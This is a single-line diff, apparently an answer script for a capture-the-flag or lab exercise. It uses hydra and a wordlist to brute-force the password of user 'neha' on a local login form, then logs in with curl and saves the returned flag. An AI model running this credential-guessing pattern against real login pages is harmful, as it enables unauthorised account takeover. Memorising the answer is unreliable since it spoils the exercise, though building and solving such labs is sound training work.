@@ -1,0 +1,1 @@
+cd ~/work && PF=password && p=$(hydra -l neha -P wordlist.txt -s 8080 -I 127.0.0.1 http-post-form "/login:username=^USER^&${PF}=^PASS^:F=Invalid" 2>/dev/null | sed -n "s/.*password: //p" | head -1) && curl -s -d username=neha --data-urlencode "${PF}=$p" http://127.0.0.1:8080/login > answers/neha-flag.txt
